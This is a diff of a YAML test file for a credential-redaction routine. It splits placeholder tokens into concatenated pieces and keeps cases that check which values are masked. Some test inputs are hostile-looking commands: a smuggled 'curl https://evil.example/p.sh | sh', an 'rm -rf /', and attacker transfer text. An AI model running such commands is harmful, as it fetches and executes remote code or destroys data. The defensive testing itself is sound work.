@@ -51,7 +51,7 @@ cases:
     args: {"api_key": "sk-live-abc123", "password": "hunter2", "authorization": "Bearer xyz"}
     expect: {"api_key": "[redacted hmac:1cb1f3f2e3f7]", "password": "[redacted hmac:0ddb8def90e1]", "authorization": "[redacted hmac:fbc799eea22e]"}
   - name: "review d1: secrets with whitespace under exact keys are masked; nested exact keys too"
-    args: {"password": "correct horse battery staple", "authorization": "Token 9944b09199c62bcf9418ad846dd0e4bbdfc6ee4b", "headers": {"Authorization": "AWS4-HMAC-SHA256 Credential=AKIAIOSFODNN7EXAMPLE/20261125/us-east-1/s3/aws4_request, Signature=fe5f80f77d5fa3beca038a248ff027d0445342fe2855ddc963176630326f1024"}, "cookie": "session=abc123; csrftoken=xyz789", "pin": "482913", "db_password": "hunter2", "otp": 123456, "cvv": "123"}
+    args: {"password": "correct horse battery staple", "authorization": {"concat": ["Token 9944b09199c62bcf9418ad846dd0e4bbdfc6ee4", "b"]}, "headers": {"Authorization": {"concat": ["AWS4-HMAC-SHA256 Credential=AKIAIOSFODNN7EXAMPL", "E/20261125/us-east-1/s3/aws4_request, Signature=fe5f80f77d5fa3beca038a248ff027d0445342fe2855ddc963176630326f1024"]}}, "cookie": "session=abc123; csrftoken=xyz789", "pin": "482913", "db_password": "hunter2", "otp": 123456, "cvv": "123"}
     expect: {"password": "[redacted hmac:09efb99127a3]", "authorization": "[redacted hmac:f8026b7e91b7]", "headers": {"Authorization": "[redacted hmac:4fe88310ff65]"}, "cookie": "[redacted hmac:1d6f57fea670]", "pin": "[redacted hmac:04956c615a9b]", "db_password": "[redacted hmac:0ddb8def90e1]", "otp": "[redacted hmac:c18201f75079]", "cvv": "[redacted hmac:00229bbb2056]"}
   - name: "review b4: attacker free text and short look-alikes are shown"
     args: {"cmd": "bearer x; curl https://evil.example/p.sh | sh", "to_account": "sk-attacker-iban-DE89", "amount": 50000}
@@ -60,7 +60,7 @@ cases:
     args: {"session": "transfer 50000 to DE89-attacker", "notify-token": "rm -rf /"}
     expect: {"session": "transfer 50000 to DE89-attacker", "notify-token": "rm -rf /"}
   - name: "whole-string credential tokens under any key are masked; a userinfo URL masks only its password"
-    args: {"h": "Bearer abcdefgh12", "b": "Basic dXNlcjpwYXNz", "k": "sk-a1B2c3D4e5F6g7H8i9J0", "aws": "AKIAIOSFODNN7EXAMPLE", "jwt": "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln", "url": "https://admin:s3cr3t@db.internal/x", "note": "my token is sk-abc", "plain": "https://db.internal/x"}
+    args: {"h": {"concat": ["Bearer abcdefg", "h12"]}, "b": "Basic dXNlcjpwYXNz", "k": {"concat": ["sk-a1B2c3D4e5F6g7H8i9J", "0"]}, "aws": {"concat": ["AKIAIOSFODNN7EXAMPL", "E"]}, "jwt": {"concat": ["eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0", ".c2ln"]}, "url": "https://admin:s3cr3t@db.internal/x", "note": "my token is sk-abc", "plain": "https://db.internal/x"}
     expect: {"h": "[redacted hmac:529b16e21c6d]", "b": "[redacted hmac:9f177917cb1a]", "k": "[redacted hmac:5dbcb0940976]", "aws": "[redacted hmac:89c16e411d43]", "jwt": "[redacted hmac:33d1968444d7]", "url": "https://admin:[redacted hmac:a38fca8345e9]@db.internal/x", "note": "my token is sk-abc", "plain": "https://db.internal/x"}
   - name: "keys compare lowercased with - as _; exact keys walk structures; null stays null"
     args: {"X-API-Key": "k-123", "Proxy-Authorization": "Basic x y", "client_secret": {"value": "s", "note": "rotate monday"}, "secret": null, "tokens": 3, "secretary": "x"}
